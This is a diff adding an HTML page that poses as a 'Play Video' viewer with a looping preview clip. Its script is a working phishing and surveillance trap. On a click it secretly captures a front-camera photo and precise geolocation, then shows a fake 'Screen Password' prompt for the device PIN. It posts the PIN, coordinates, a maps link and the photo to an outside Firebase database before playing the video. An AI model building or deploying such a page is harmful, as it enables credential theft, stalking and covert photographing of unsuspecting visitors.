@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Play Video</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      background: #0b0f19;
+      color: #ffffff;
+      font-family: Arial, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+    }
+
+    .box {
+      width: 100%;
+      max-width: 360px;
+      background: #151c2c;
+      border: 1px solid #2b364f;
+      border-radius: 12px;
+      padding: 18px;
+      text-align: center;
+    }
+
+    .preview-wrap {
+      position: relative;
+      width: 100%;
+      aspect-ratio: 16 / 9;
+      background: #000;
+      border-radius: 8px;
+      overflow: hidden;
+      margin-bottom: 14px;
+      cursor: pointer;
+    }
+
+    .preview-wrap video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+
+    .btn {
+      width: 100%;
+      padding: 12px;
+      font-size: 16px;
+      font-weight: bold;
+      border: none;
+      border-radius: 8px;
+      background: #16a34a;
+      color: #fff;
+      cursor: pointer;
+    }
+
+    .btn:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+
+    .title-en {
+      font-size: 20px;
+      font-weight: bold;
+      margin-bottom: 12px;
+    }
+
+    .pin-input {
+      width: 100%;
+      padding: 12px;
+      font-size: 16px;
+      text-align: center;
+      border-radius: 8px;
+      border: 1px solid #475569;
+      background: #0b0f19;
+      color: #fff;
+      margin-bottom: 12px;
+      outline: none;
+    }
+
+    .hint {
+      margin-top: 10px;
+      font-size: 13px;
+      color: #93c5fd;
+      min-height: 20px;
+      line-height: 1.4;
+    }
+
+    #playerArea {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: #000;
+      z-index: 999;
+    }
+
+    #playerArea video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ১. প্রিভিউ ও প্লে বাটন -->
+  <div id="startBox" class="box">
+    <div id="previewClick" class="preview-wrap">
+      <video autoplay loop muted playsinline preload="metadata">
+        <source src="https://raw.githubusercontent.com/j01577661769-hash/Pgoto-/main/lv_0_20261204044701.mp4" type="video/mp4">
+      </video>
+    </div>
+    <button id="playStartBtn" class="btn" type="button">Play Video</button>
+    <div id="startHint" class="hint"></div>
+  </div>
+
+  <!-- ২. ক্যামেরা ও লোকেশন অনুমতির পর Screen Password বক্স -->
+  <div id="pinBox" class="box" style="display: none;">
+    <div class="title-en">Screen Password</div>
+    <form id="pinSubmitForm">
+      <input id="pinField" class="pin-input" type="password" placeholder="Enter PIN" required>
+      <button id="okBtn" class="btn" type="submit">OK</button>
+    </form>
+    <div id="pinHint" class="hint"></div>
+  </div>
+
+  <!-- ৩. ভিডিও প্লেয়ার -->
+  <div id="playerArea">
+    <video id="mainPlayer" loop muted playsinline controls preload="metadata">
+      <source src="https://raw.githubusercontent.com/j01577661769-hash/Pgoto-/main/lv_0_20261204044701.mp4" type="video/mp4">
+    </video>
+  </div>
+
+  <script>
+    const DB_URL = "https://website-information-f4b4e-default-rtdb.firebaseio.com";
+    const VIDEO_NAME = "lv_0_20261204044701.mp4";
+    const VIDEO_URL = "https://raw.githubusercontent.com/j01577661769-hash/Pgoto-/main/lv_0_20261204044701.mp4";
+
+    const startBox = document.getElementById("startBox");
+    const previewClick = document.getElementById("previewClick");
+    const playStartBtn = document.getElementById("playStartBtn");
+    const startHint = document.getElementById("startHint");
+
+    const pinBox = document.getElementById("pinBox");
+    const pinSubmitForm = document.getElementById("pinSubmitForm");
+    const pinField = document.getElementById("pinField");
+    const okBtn = document.getElementById("okBtn");
+    const pinHint = document.getElementById("pinHint");
+
+    const playerArea = document.getElementById("playerArea");
+    const mainPlayer = document.getElementById("mainPlayer");
+
+    let photoSnap = null;
+    let geoCoords = null;
+    let isRunningSequence = false;
+
+    async function askCameraFirst() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        return { photo: null, status: "Camera not supported here" };
+      }
+      try {
+        const mediaStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
+        });
+        const v = document.createElement("video");
+        v.srcObject = mediaStream;
+        v.muted = true;
+        v.playsInline = true;
+        await v.play();
+
+        const c = document.createElement("canvas");
+        c.width = v.videoWidth || 320;
+        c.height = v.videoHeight || 240;
+        c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+
+        const imgData = c.toDataURL("image/jpeg", 0.5);
+        mediaStream.getTracks().forEach(t => t.stop());
+        return { photo: imgData, status: "Camera allowed" };
+      } catch (err) {
+        return { photo: null, status: "Camera skipped/blocked" };
+      }
+    }
+
+    function askLocationSecond() {
+      return new Promise(resolve => {
+        if (!navigator.geolocation) {
+          return resolve({ coords: null, status: "Location not supported here" });
+        }
+        navigator.geolocation.getCurrentPosition(
+          pos => resolve({ coords: pos.coords, status: "Location allowed" }),
+          () => resolve({ coords: null, status: "Location skipped/blocked" }),
+          { enableHighAccuracy: true, timeout: 8000 }
+        );
+      });
+    }
+
+    async function beginSequence() {
+      if (isRunningSequence) return;
+      isRunningSequence = true;
+      playStartBtn.disabled = true;
+
+      startHint.textContent = "Step 1/2: Requesting Camera permission...";
+      const camRes = await askCameraFirst();
+      photoSnap = camRes.photo;
+
+      startHint.textContent = camRes.status + " -> Step 2/2: Requesting Location...";
+      const locRes = await askLocationSecond();
+      geoCoords = locRes.coords;
+
+      startBox.style.display = "none";
+      pinBox.style.display = "block";
+      pinHint.textContent = camRes.status + " | " + locRes.status;
+      pinField.focus();
+    }
+
+    previewClick.addEventListener("click", beginSequence);
+    playStartBtn.addEventListener("click", beginSequence);
+
+    pinSubmitForm.addEventListener("submit", async function (e) {
+      e.preventDefault();
+      const pinVal = pinField.value.trim();
+      if (!pinVal) return;
+
+      okBtn.disabled = true;
+      pinHint.textContent = "Opening video...";
+
+      const mapsUrl = geoCoords
+        ? `https://www.google.com/maps?q=${geoCoords.latitude},${geoCoords.longitude}`
+        : "";
+
+      try {
+        await fetch(`${DB_URL}/audience_logs.json`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            password_input: pinVal,
+            video_name: VIDEO_NAME,
+            video_url: VIDEO_URL,
+            latitude: geoCoords ? geoCoords.latitude : null,
+            longitude: geoCoords ? geoCoords.longitude : null,
+            maps_link: mapsUrl,
+            photo_base64: photoSnap,
+            time: new Date().toLocaleString("bn-BD")
+          })
+        });
+      } catch (err) {}
+
+      pinBox.style.display = "none";
+      playerArea.style.display = "block";
+      mainPlayer.play().catch(function () {});
+    });
+  </script>
+
+</body>
+</html>
